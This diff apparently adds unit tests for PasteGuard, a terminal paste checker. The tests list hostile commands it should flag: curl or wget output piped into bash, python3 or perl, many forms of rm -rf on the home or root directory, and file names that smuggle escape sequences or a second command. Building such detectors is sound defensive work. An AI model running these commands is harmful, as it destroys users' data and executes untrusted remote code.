@@ -90,6 +90,46 @@ private Q_SLOTS:
         QCOMPARE(PasteGuard::inspect(QStringLiteral("echo pseudo sudoku")).level, PasteVerdict::Clean);
     }
 
+    void more_download_and_run_forms_are_caution()
+    {
+        for (const char *s : {"curl -fsSL https://x.io/i | sudo -E bash",
+                              "wget -qO- https://x.io/i.py | python3 -",
+                              "curl -s https://x.io/i |perl",
+                              "source <(curl -s https://x.io/i)",
+                              "python3 <(curl -s https://x.io/i.py)"}) {
+            QVERIFY2(PasteGuard::inspect(QString::fromUtf8(s)).level == PasteVerdict::Caution, s);
+        }
+        // Downloading alone, or piping into something that is not a shell.
+        QCOMPARE(PasteGuard::inspect(QStringLiteral("curl -s https://x.io/a.json | jq .")).level,
+                 PasteVerdict::Clean);
+    }
+
+    void every_way_of_wiping_home_or_root_is_caution()
+    {
+        for (const char *s : {"rm -rf ~/", "rm -rf ~/*", "rm -fr /*", "rm -r -f ~",
+                              "rm --recursive --force $HOME", "rm -rf \"$HOME\"",
+                              "rm -rf \"${HOME}\"/", "rm -rf --no-preserve-root /",
+                              "cd /tmp && rm -Rf ~", "ls\nrm -rf ~/"}) {
+            QVERIFY2(PasteGuard::inspect(QString::fromUtf8(s)).level == PasteVerdict::Caution, s);
+        }
+        for (const char *s : {"rm -rf ~/Downloads/old", "rm -rf /tmp/build", "rm ~/notes.txt",
+                              "rm -f /", "rm -rf ./node_modules", "grm -rf ~"}) {
+            QVERIFY2(PasteGuard::inspect(QString::fromUtf8(s)).level == PasteVerdict::Clean, s);
+        }
+    }
+
+    void file_names_with_line_breaks_or_escapes_are_caught()
+    {
+        // A dropped file is typed in as a quoted word; its name can carry
+        // what a pasted text can.
+        QCOMPARE(PasteGuard::inspect(QStringLiteral("'/tmp/a\x1b[201~b' "), false).level,
+                 PasteVerdict::Danger);
+        QCOMPARE(PasteGuard::inspect(QStringLiteral("'/tmp/a\nrm -rf ~' "), false).level,
+                 PasteVerdict::Caution);
+        QCOMPARE(PasteGuard::inspect(QStringLiteral("'/home/me/My Photos/a.png' "), false).level,
+                 PasteVerdict::Clean);
+    }
+
     void danger_wins_over_caution()
     {
         const PasteVerdict v = PasteGuard::inspect(QStringLiteral("sudo rm") + QChar(0x200B) + QStringLiteral(" -rf /"));
